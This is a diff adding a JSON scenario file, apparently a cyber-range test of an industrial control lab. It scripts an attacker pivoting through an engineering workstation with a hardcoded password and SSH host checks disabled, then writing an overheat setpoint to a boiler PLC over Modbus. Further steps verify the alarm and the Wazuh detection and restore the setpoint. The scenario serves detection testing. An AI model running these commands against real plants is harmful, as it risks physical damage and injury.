@@ -1,0 +1,63 @@
+{
+  "steps": [
+    {
+      "title": "The controllers cannot be reached from outside",
+      "on_node": "redteam",
+      "command": "nc -z -w 4 plc-boiler 502; echo exit=$?",
+      "verify": {
+        "kind": "exec",
+        "on_node": "redteam",
+        "command": "! nc -z -w 4 plc-boiler 502"
+      }
+    },
+    {
+      "title": "From outside, log in to the engineering workstation and read the boiler",
+      "on_node": "redteam",
+      "command": "sshpass -p 'Plant!2025' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR engineer@eng-ws01 'mbpoll -1 -m tcp -a 1 -t 4 -0 -r 0 -c 1 plc-boiler' | tee /tmp/read.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "redteam",
+        "command": "grep -qE '^\\[0\\]:' /tmp/read.txt"
+      }
+    },
+    {
+      "title": "Set the boiler far too hot through the workstation",
+      "on_node": "redteam",
+      "command": "sshpass -p 'Plant!2025' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR engineer@eng-ws01 'mbpoll -1 -q -m tcp -a 1 -t 4 -0 -r 1024 plc-boiler 1300'",
+      "verify": {
+        "kind": "exec",
+        "on_node": "eng-ws01",
+        "command": "for i in $(seq 1 30); do mbpoll -1 -q -m tcp -a 1 -t 0 -0 -r 1 -c 1 plc-boiler | grep -qE '^\\[1\\]:[^0-9]*1' && exit 0; sleep 3; done; exit 1"
+      }
+    },
+    {
+      "title": "The control screen shows the overheat alarm",
+      "verify": {
+        "kind": "exec",
+        "on_node": "eng-ws01",
+        "command": "curl -s -m 8 -G --data-urlencode 'ids=[\"plc-boiler.overheat\"]' http://hmi01:1881/api/getTagValue | jq -e '.[0].value | tostring | . == \"1\" or . == \"true\"'"
+      }
+    },
+    {
+      "title": "Wazuh reported the write and who sent it",
+      "verify": {
+        "kind": "exec",
+        "on_node": "wazuh-manager",
+        "command": "grep '\"id\":\"100240\"' /var/ossec/logs/alerts/alerts.json | grep -q '10.50.10.20'"
+      }
+    },
+    {
+      "title": "The control screen puts the temperature back",
+      "on_node": "eng-ws01",
+      "command": "curl -s -m 8 -H 'Content-Type: application/json' -d '{\"tags\": [{\"id\": \"plc-boiler.setpoint\", \"value\": 70}]}' http://hmi01:1881/api/setTagValue",
+      "verify": {
+        "kind": "exec",
+        "on_node": "eng-ws01",
+        "command": "mbpoll -1 -q -m tcp -a 1 -t 4 -0 -r 1024 -c 1 plc-boiler | grep -qE '^\\[1024\\]:[^0-9]*700$'"
+      }
+    }
+  ],
+  "break": {
+    "stop": "plc-boiler"
+  }
+}
